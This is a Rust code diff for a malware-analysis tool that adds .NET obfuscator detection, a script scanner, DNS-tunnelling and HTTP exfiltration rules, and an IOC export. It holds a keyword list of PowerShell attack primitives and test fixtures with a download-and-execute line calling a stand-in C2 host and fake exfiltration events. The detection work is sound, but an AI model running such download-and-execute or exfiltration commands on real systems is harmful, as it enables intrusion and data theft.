@@ -4,8 +4,9 @@ pub mod export;
 pub mod rules;
 
 pub use export::{
-    defang_indicator, render_attack_navigator_layer, render_defanged_iocs, render_markdown_summary,
-    render_misp_event, render_sigma_rule, render_stix_bundle, render_yara_rule,
+    defang_indicator, render_attack_navigator_layer, render_defanged_iocs, render_iocs_json,
+    render_markdown_summary, render_misp_event, render_sigma_rule, render_stix_bundle,
+    render_yara_rule,
 };
 
 use kinedex_protocol::{EventKind, TelemetryEvent, encode_hex};
@@ -105,6 +106,8 @@ pub struct PeMetadata {
     pub timestomp_hint: Option<String>,
     #[serde(default)]
     pub version_info: Option<PeVersionInfo>,
+    #[serde(default)]
+    pub is_dotnet: bool,
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Serialize, Deserialize)]
@@ -778,6 +781,7 @@ pub fn inspect_pe_bytes(bytes: &[u8]) -> PeMetadata {
         packer_sections: Vec::new(),
         timestomp_hint: None,
         version_info: None,
+        is_dotnet: false,
     };
 
     if bytes.len() < 64 || &bytes[0..2] != b"MZ" {
@@ -1001,6 +1005,16 @@ pub fn inspect_pe_bytes(bytes: &[u8]) -> PeMetadata {
     });
 
     let version_info = extract_pe_version_info(bytes, &sections, &spans);
+    let is_dotnet = if let Some((dd_base, num_dd)) = dd_layout
+        && num_dd >= 15
+        && dd_base + 120 <= opt_end
+    {
+        let clr_rva = read_u32_le(bytes, dd_base + 112).unwrap_or(0);
+        let clr_size = read_u32_le(bytes, dd_base + 116).unwrap_or(0);
+        clr_rva != 0 && clr_size > 0
+    } else {
+        false
+    };
 
     PeMetadata {
         is_pe: true,
@@ -1025,6 +1039,7 @@ pub fn inspect_pe_bytes(bytes: &[u8]) -> PeMetadata {
         packer_sections,
         timestomp_hint,
         version_info,
+        is_dotnet,
     }
 }
 
@@ -1625,13 +1640,42 @@ pub fn analyze_telemetry(
                 evidence: pe_anomalies,
             });
         }
+
+        if pe.is_dotnet {
+            const DOTNET_OBFUSCATORS: &[&str] = &[
+                "ConfuserEx",
+                "SmartAssembly",
+                "Babel.Obfuscator",
+                ".NET Reactor",
+                "Eazfuscator",
+                "DeepSeaObfuscator",
+            ];
+            let obfuscator_hits: Vec<String> = DOTNET_OBFUSCATORS
+                .iter()
+                .filter(|m| bytes_contain_ascii_ci(sample_bytes, m.as_bytes()))
+                .map(|m| format!("Managed .NET CLR + {m}"))
+                .collect();
+            if !obfuscator_hits.is_empty() {
+                findings.push(BehavioralFinding {
+                    rule_id: "KDX-STAT-008".to_string(),
+                    title: "Korunmuş / Obfuscated .NET veya Betik Yükü".to_string(),
+                    mitre_technique: "T1027 (Obfuscated Files or Information)".to_string(),
+                    severity: Severity::Medium,
+                    evidence: obfuscator_hits,
+                });
+            }
+        }
+    }
+
+    let mut decoded_commands = decode_encoded_commands(events);
+    if static_pe.as_ref().is_none_or(|pe| !pe.is_pe) {
+        analyze_non_pe_script(sample_bytes, &mut findings, &mut decoded_commands);
     }
 
     let extra_rules_dir = Path::new("rules");
     let loaded_rules = rules::load_rules(extra_rules_dir.is_dir().then_some(extra_rules_dir));
     findings.extend(rules::evaluate_dynamic_rules(&loaded_rules, events));
 
-    let decoded_commands = decode_encoded_commands(events);
     if !decoded_commands.is_empty() {
         let synthetic_events: Vec<TelemetryEvent> = decoded_commands
             .iter()
@@ -1704,6 +1748,35 @@ pub fn analyze_telemetry(
         }
     }
 
+    let mut exfil_hits = Vec::new();
+    for ev in events {
+        if ev.kind == EventKind::DnsQuery {
+            let left = ev.detail.trim().split('.').next().unwrap_or("");
+            if ev.detail.len() >= 48 && left.len() >= 28 && shannon_entropy(left.as_bytes()) >= 3.5
+            {
+                let item = format!("DNS Tunneling: {}", ev.detail);
+                if !exfil_hits.contains(&item) {
+                    exfil_hits.push(item);
+                }
+            }
+        } else if ev.kind == EventKind::NetworkConnection {
+            let is_txt = ev.detail.starts_with("dns-qtype:TXT:");
+            let is_post_body = ev.detail.starts_with("http POST ") && ev.detail.contains("; body=");
+            if (is_txt || is_post_body) && !exfil_hits.contains(&ev.detail) {
+                exfil_hits.push(ev.detail.clone());
+            }
+        }
+    }
+    if !exfil_hits.is_empty() {
+        findings.push(BehavioralFinding {
+            rule_id: "KDX-NET-004".to_string(),
+            title: "Şüpheli DNS Tüneli / HTTP Veri Sızdırma (Exfiltration)".to_string(),
+            mitre_technique: "T1048 (Exfiltration Over Alternative Protocol)".to_string(),
+            severity: Severity::High,
+            evidence: exfil_hits,
+        });
+    }
+
     let raw_score: u16 = findings.iter().map(|f| f.severity.weight() as u16).sum();
     let risk_score = raw_score.min(100) as u8;
     let verdict = verdict_for_score(risk_score);
@@ -1773,10 +1846,112 @@ pub fn classify_mitre_tactic(technique: &str) -> &'static str {
         || code.starts_with("T1568")
     {
         "Command and Control"
+    } else if code.starts_with("T1048") {
+        "Exfiltration"
     } else if code.starts_with("T1490") || code.starts_with("T1565") {
         "Impact"
     } else {
         "Other"
+    }
+}
+
+fn analyze_non_pe_script(
+    sample_bytes: &[u8],
+    findings: &mut Vec<BehavioralFinding>,
+    decoded_commands: &mut Vec<DecodedPayload>,
+) {
+    if !(16..=2_097_152).contains(&sample_bytes.len())
+        || sample_bytes.starts_with(b"Microsoft C/C++ MSF")
+    {
+        return;
+    }
+    let printable = sample_bytes
+        .iter()
+        .filter(|&&b| (0x20..=0x7e).contains(&b) || matches!(b, b'\r' | b'\n' | b'\t'))
+        .count();
+    if printable * 100 < sample_bytes.len() * 85 {
+        return;
+    }
+    let Ok(text) = std::str::from_utf8(sample_bytes) else {
+        return;
+    };
+    let lower = text.to_ascii_lowercase();
+    const SCRIPT_PRIMITIVES: &[&str] = &[
+        "invoke-expression",
+        "frombase64string",
+        "downloadstring",
+        "downloadfile",
+        "net.webclient",
+        "wscript.shell",
+        "-encodedcommand",
+        "set-mppreference",
+        "disablerealtimemonitoring",
+        "vssadmin delete shadows",
+        "activexobject",
+        "msxml2.xmlhttp",
+        "shell.application",
+    ];
+    let mut hits: Vec<String> = SCRIPT_PRIMITIVES
+        .iter()
+        .filter(|kw| lower.contains(**kw))
+        .map(|kw| (*kw).to_string())
+        .collect();
+    if lower
+        .split_whitespace()
+        .any(|tok| matches!(tok, "iex" | "-enc" | "-ec"))
+    {
+        hits.push("iex/-enc".to_string());
+    }
+    if hits.len() < 2 {
+        return;
+    }
+
+    findings.push(BehavioralFinding {
+        rule_id: "KDX-STAT-008".to_string(),
+        title: "Şüpheli Betik / Script İndirici (PS/VBS/HTA/Batch)".to_string(),
+        mitre_technique: "T1059 (Command and Scripting Interpreter)".to_string(),
+        severity: Severity::High,
+        evidence: hits,
+    });
+
+    let ind = extract_static_indicators(sample_bytes);
+    let external_urls: Vec<String> = ind
+        .urls
+        .into_iter()
+        .filter(|u| !is_benign_toolchain_url(u))
+        .collect();
+    if !external_urls.is_empty() && !findings.iter().any(|f| f.rule_id == "KDX-STAT-004") {
+        findings.push(BehavioralFinding {
+            rule_id: "KDX-STAT-004".to_string(),
+            title: "Betik İçinde Gömülü Harici C2 / İndirme URL'leri".to_string(),
+            mitre_technique: "T1071 (Application Layer Protocol)".to_string(),
+            severity: Severity::Low,
+            evidence: external_urls,
+        });
+    }
+
+    let tokens: Vec<&str> = text.split_whitespace().collect();
+    for pair in tokens.windows(2) {
+        let flag = pair[0].to_ascii_lowercase();
+        if matches!(
+            flag.as_str(),
+            "-encodedcommand" | "/encodedcommand" | "-enc" | "-ec"
+        ) {
+            let payload = pair[1].trim_matches(|c: char| matches!(c, '"' | '\'' | ';' | ')'));
+            if payload.len() >= 8
+                && let Some(raw) = decode_base64(payload)
+                && let Some(decoded_text) = decode_utf16le_or_utf8_text(&raw)
+                && !decoded_commands
+                    .iter()
+                    .any(|d| d.decoded_text == decoded_text)
+            {
+                decoded_commands.push(DecodedPayload {
+                    source: "script-static-encoded-command".to_string(),
+                    encoded_preview: payload.chars().take(48).collect(),
+                    decoded_text,
+                });
+            }
+        }
     }
 }
 
@@ -1789,6 +1964,7 @@ fn build_kill_chain(findings: &[BehavioralFinding]) -> Vec<KillChainStage> {
         "Discovery",
         "Lateral Movement",
         "Command and Control",
+        "Exfiltration",
         "Impact",
         "Other",
     ];
@@ -1860,8 +2036,16 @@ fn derive_behavioral_tags(
                 tags.insert("beaconing".to_string());
                 tags.insert("c2-network".to_string());
             }
+            "KDX-NET-004" => {
+                tags.insert("exfiltration".to_string());
+                tags.insert("c2-network".to_string());
+            }
             "KDX-STAT-001" | "KDX-STAT-002" | "KDX-STAT-005" | "KDX-STAT-007" => {
                 tags.insert("packed".to_string());
+            }
+            "KDX-STAT-008" => {
+                tags.insert("script-or-dotnet".to_string());
+                tags.insert("obfuscation".to_string());
             }
             "KDX-STAT-006" => {
                 tags.insert("evasion".to_string());
@@ -1877,6 +2061,8 @@ fn derive_behavioral_tags(
             tags.insert("dropper".to_string());
         } else if code.starts_with("T1071") {
             tags.insert("c2-network".to_string());
+        } else if code.starts_with("T1048") {
+            tags.insert("exfiltration".to_string());
         } else if code.starts_with("T1568") {
             tags.insert("dga".to_string());
         } else if code.starts_with("T1547")
@@ -2069,6 +2255,9 @@ pub fn render_html_report(report: &AnalysisReport, events: &[TelemetryEvent]) ->
             if pe.has_tls_callbacks {
                 base.push_str(" · <strong>TLS Dir:</strong> Present");
             }
+            if pe.is_dotnet {
+                base.push_str(" · <strong>Runtime:</strong> .NET CLR");
+            }
             if !pe.packer_sections.is_empty()
                 || pe.timestomp_hint.is_some()
                 || (pe.has_tls_callbacks && pe.high_entropy_packed_hint)
@@ -2259,6 +2448,7 @@ pub fn render_html_report(report: &AnalysisReport, events: &[TelemetryEvent]) ->
     let sigma_json = embed_script_json(&render_sigma_rule(report));
     let nav_json = embed_script_json(&render_attack_navigator_layer(report));
     let misp_json = embed_script_json(&render_misp_event(report));
+    let iocs_json = embed_script_json(&render_iocs_json(report));
     let tags_html = if report.tags.is_empty() {
         String::new()
     } else {
@@ -2319,6 +2509,13 @@ pub fn render_html_report(report: &AnalysisReport, events: &[TelemetryEvent]) ->
   th, td {{ border-bottom:1px solid var(--line); padding:8px; text-align:left; font-size:12.5px; }}
   code {{ font-family:Consolas, monospace; color:#9effbb; word-break:break-all; }}
   ul {{ margin:8px 0 0 18px; padding:0; }}
+  @media print {{
+    body {{ background:#ffffff; color:#111111; max-width:none; margin:0; }}
+    .card {{ background:#ffffff; border-color:#cccccc; break-inside:avoid; }}
+    h1, h2 {{ color:#0a6b32; }}
+    code {{ color:#111111; }}
+    .btn {{ display:none; }}
+  }}
 </style>
 </head>
 <body>
@@ -2347,6 +2544,7 @@ pub fn render_html_report(report: &AnalysisReport, events: &[TelemetryEvent]) ->
         <button class="btn" style="margin-left:0" onclick="downloadArtifact('kdx-sigma','sigma-rule.yml')">Sigma İndir</button>
         <button class="btn" style="margin-left:0" onclick="downloadArtifact('kdx-nav','attack-layer.json')">ATT&amp;CK Navigator</button>
         <button class="btn" style="margin-left:0" onclick="downloadArtifact('kdx-misp','misp-event.json')">MISP JSON</button>
+        <button class="btn" style="margin-left:0" onclick="downloadArtifact('kdx-iocs-json','iocs.json')">IOC JSON</button>
       </div>
     </div>
   </div>
@@ -2379,6 +2577,7 @@ pub fn render_html_report(report: &AnalysisReport, events: &[TelemetryEvent]) ->
 <script type="application/json" id="kdx-sigma">{sigma_json}</script>
 <script type="application/json" id="kdx-nav">{nav_json}</script>
 <script type="application/json" id="kdx-misp">{misp_json}</script>
+<script type="application/json" id="kdx-iocs-json">{iocs_json}</script>
 <script>
 function filterKind(kind, btn) {{
   document.querySelectorAll('tbody tr').forEach(r => {{
@@ -2433,6 +2632,7 @@ function downloadArtifact(elId, filename) {{
         sigma_json = sigma_json,
         nav_json = nav_json,
         misp_json = misp_json,
+        iocs_json = iocs_json,
     )
 }
 
@@ -3057,5 +3257,80 @@ mod tests {
             quarantine_rel_path: "artifacts/2222_drop.dll.kinedex-quarantine".to_string(),
         }]);
         assert!(rep.tags.contains(&"dropper".to_string()));
+    }
+
+    #[test]
+    fn detects_dotnet_clr_obfuscator_and_malicious_ps1_script_without_pdb_fp() {
+        // 1. PDB fixture must never trigger KDX-STAT-008
+        let pdb_bytes = b"Microsoft C/C++ MSF 7.00\r\nDS\0invoke-expression\0downloadstring\0";
+        let pdb_rep = analyze_telemetry("case-pdb", &"a".repeat(64), pdb_bytes, &[]);
+        assert_eq!(pdb_rep.risk_score, 0);
+        assert!(pdb_rep.findings.is_empty());
+
+        // 2. Malicious PowerShell script with Base64 payload + URL
+        let ps1 = b"$c = New-Object Net.WebClient; $d = $c.DownloadString('http://c2.evil.test/s.ps1'); IEX $d; powershell -enc SQBFAFgA";
+        let ps1_rep = analyze_telemetry("case-ps1", &"b".repeat(64), ps1, &[]);
+        assert!(ps1_rep.findings.iter().any(|f| f.rule_id == "KDX-STAT-008"));
+        assert!(ps1_rep.findings.iter().any(|f| f.rule_id == "KDX-STAT-004"));
+        assert!(
+            ps1_rep
+                .decoded_commands
+                .iter()
+                .any(|d| d.decoded_text == "IEX")
+        );
+        assert!(ps1_rep.tags.contains(&"script-or-dotnet".to_string()));
+
+        // 3. Managed .NET CLR assembly with ConfuserEx marker
+        let mut pe = vec![0u8; 0x500];
+        pe[0..2].copy_from_slice(b"MZ");
+        pe[0x3c..0x40].copy_from_slice(&0x80u32.to_le_bytes());
+        pe[0x80..0x84].copy_from_slice(b"PE\0\0");
+        pe[0x84..0x86].copy_from_slice(&0x014cu16.to_le_bytes());
+        pe[0x86..0x88].copy_from_slice(&1u16.to_le_bytes());
+        pe[0x88..0x8c].copy_from_slice(&1_750_000_000u32.to_le_bytes());
+        pe[0x94..0x96].copy_from_slice(&0xe0u16.to_le_bytes());
+        pe[0x98..0x9a].copy_from_slice(&0x010bu16.to_le_bytes());
+        pe[0x98 + 92..0x98 + 96].copy_from_slice(&16u32.to_le_bytes());
+        // COM Descriptor [14] at dd_base(96) + 112
+        pe[0x98 + 96 + 112..0x98 + 96 + 116].copy_from_slice(&0x2000u32.to_le_bytes());
+        pe[0x98 + 96 + 116..0x98 + 96 + 120].copy_from_slice(&72u32.to_le_bytes());
+        pe.extend_from_slice(b"\0ConfuserEx v1.0\0");
+
+        let dotnet_rep = analyze_telemetry("case-dotnet", &"c".repeat(64), &pe, &[]);
+        assert!(dotnet_rep.static_pe.as_ref().is_some_and(|p| p.is_dotnet));
+        assert!(
+            dotnet_rep
+                .findings
+                .iter()
+                .any(|f| f.rule_id == "KDX-STAT-008")
+        );
+        let html = render_html_report(&dotnet_rep, &[]);
+        assert!(html.contains(".NET CLR"));
+        assert!(html.contains("@media print"));
+    }
+
+    #[test]
+    fn detects_dns_tunneling_and_http_post_exfiltration_kdx_net_004() {
+        let events = vec![
+            TelemetryEvent::new_now(
+                EventKind::DnsQuery,
+                "a1b2c3d4e5f6g7h8i9j0k1l2m3n4o5p6q7r8.tun.evil.invalid",
+                TelemetrySource::HostNetworkSink,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::NetworkConnection,
+                "dns-qtype:TXT:cmd.tun.evil.invalid",
+                TelemetrySource::HostNetworkSink,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::NetworkConnection,
+                "http POST drop.evil.invalid/upload [ua=Agent; body=hostname=SANDBOX] (127.0.0.1:90)",
+                TelemetrySource::HostNetworkSink,
+            ),
+        ];
+        let rep = analyze_telemetry("case-exfil", &"d".repeat(64), b"plain", &events);
+        assert!(rep.findings.iter().any(|f| f.rule_id == "KDX-NET-004"));
+        assert!(rep.tags.contains(&"exfiltration".to_string()));
+        assert!(rep.kill_chain.iter().any(|k| k.tactic == "Exfiltration"));
     }
 }
